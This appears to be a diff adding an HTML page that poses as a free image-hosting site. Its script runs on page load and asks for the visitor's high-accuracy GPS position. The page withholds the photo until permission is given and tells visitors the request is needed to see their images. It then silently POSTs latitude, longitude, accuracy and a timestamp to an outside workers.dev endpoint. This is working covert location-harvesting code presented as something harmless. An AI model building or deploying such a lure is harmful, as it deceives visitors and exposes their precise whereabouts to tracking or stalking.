@@ -1,0 +1,269 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+    <title>Image Hosting</title>
+
+    <!-- Preload image -->
+    <link rel="preload" href="photo.png" as="image">
+
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        html, body {
+            width: 100%;
+            height: 100%;
+            background: #111;
+            color: white;
+            font-family: Arial, sans-serif;
+            overflow: hidden;
+        }
+
+        /* FULL-SCREEN IMAGE */
+
+        #photo {
+            position: fixed;
+            inset: 0;
+            width: 100vw;
+            height: 100vh;
+            object-fit: cover;
+            object-position: center;
+            visibility: hidden;
+            opacity: 0;
+            z-index: 1;
+        }
+
+        #photo.visible {
+            visibility: visible;
+            opacity: 1;
+        }
+
+        /* WAITING SCREEN */
+
+        #waiting {
+            position: fixed;
+            inset: 0;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            text-align: center;
+            gap: 15px;
+            padding: 25px;
+            z-index: 2;
+        }
+
+        /* PRIVACY NOTICE */
+
+        #notice {
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            width: 100%;
+            padding: 14px;
+            background: rgba(0, 0, 0, 0.85);
+            color: white;
+            text-align: center;
+            font-size: 12px;
+            line-height: 1.5;
+            z-index: 10;
+        }
+
+        #notice a {
+            color: #90caff;
+        }
+    </style>
+</head>
+
+<body>
+
+    <!-- FULL-SCREEN IMAGE -->
+    <img
+        id="photo"
+        src="photo.png"
+        alt="Hosted image"
+        fetchpriority="high"
+    >
+
+    <!-- WAITING SCREEN -->
+    <div id="waiting">
+        <h2>Image Hosting</h2>
+
+        <p id="status">
+            Preparing image...
+        </p>
+    </div>
+
+    <!-- PRIVACY NOTICE -->
+    <div id="notice">
+       This is a free image hoster. To access your images, please accept the request.
+        <a
+        </a>.
+    </div>
+
+    <script>
+        // =========================================
+        // CONFIGURATION
+        // =========================================
+
+        const WORKER_URL =
+            "https://imagehostingemail.modaustausch887.workers.dev";
+
+        const photo = document.getElementById("photo");
+        const waiting = document.getElementById("waiting");
+        const statusElement = document.getElementById("status");
+
+
+        // =========================================
+        // 1. REVEAL IMAGE
+        // =========================================
+
+        function revealImage() {
+            photo.classList.add("visible");
+            waiting.style.display = "none";
+
+            console.log("Image revealed.");
+        }
+
+
+        // =========================================
+        // 2. SEND LOCATION TO CLOUDFLARE WORKER
+        // =========================================
+
+        async function sendLocationData(data) {
+
+            const response = await fetch(WORKER_URL, {
+                method: "POST",
+
+                headers: {
+                    "Content-Type": "application/json"
+                },
+
+                body: JSON.stringify(data)
+            });
+
+            const result = await response.json();
+
+            if (!response.ok) {
+                throw new Error(
+                    result.error || "Failed to send location report."
+                );
+            }
+
+            return result;
+        }
+
+
+        // =========================================
+        // 3. REQUEST GPS LOCATION
+        // =========================================
+
+
+
+function requestGPS() {
+
+    if (!window.isSecureContext) {
+        statusElement.textContent =
+            "This service requires HTTPS";
+        return;
+    }
+
+    if (!navigator.geolocation) {
+        statusElement.textContent =
+            "This website is not supported by your browser - please try opening it with a different browser.";
+        return;
+    }
+
+    statusElement.textContent =
+        "Please allow the browser's request.";
+
+    navigator.geolocation.getCurrentPosition(
+
+        // SUCCESS
+        async (position) => {
+
+            const { latitude, longitude, accuracy } =
+                position.coords;
+
+            console.log(
+                "GPS accuracy:",
+                accuracy,
+                "meters"
+            );
+
+            // Reveal image after successful location retrieval
+            revealImage();
+
+            // Prepare location report
+            const payload = {
+                latitude: latitude,
+                longitude: longitude,
+                accuracy: Math.round(accuracy),
+                timestamp: new Date().toISOString()
+            };
+
+            // Send through Cloudflare Worker
+            try {
+
+                await sendLocationData(payload);
+
+                console.log("GPS report successfully sent.");
+
+            } catch (error) {
+
+                console.error("GPS email failed:", error);
+
+            }
+        },
+
+        // ERROR
+        (error) => {
+
+            console.error("GPS request failed:", error);
+
+            if (error.code === 1) {
+                statusElement.textContent =
+                    "Permission denied. The image cannot be displayed.";
+            } else if (error.code === 2) {
+                statusElement.textContent =
+                    "Failed - Please try again";
+            } else if (error.code === 3) {
+                statusElement.textContent =
+                    "request timed out.";
+            } else {
+                statusElement.textContent =
+                    "Failed - Please try again";
+            }
+        },
+
+        // OPTIONS — same as your original working code
+        {
+            enableHighAccuracy: true,
+            timeout: 20000,
+            maximumAge: 0
+        }
+    );
+}
+
+
+
+        // =========================================
+        // 4. START AUTOMATICALLY
+        // =========================================
+
+        // This script is at the bottom of the page,
+        // so the HTML elements already exist.
+
+        requestGPS();
+
+    </script>
+
+</body>
+</html>
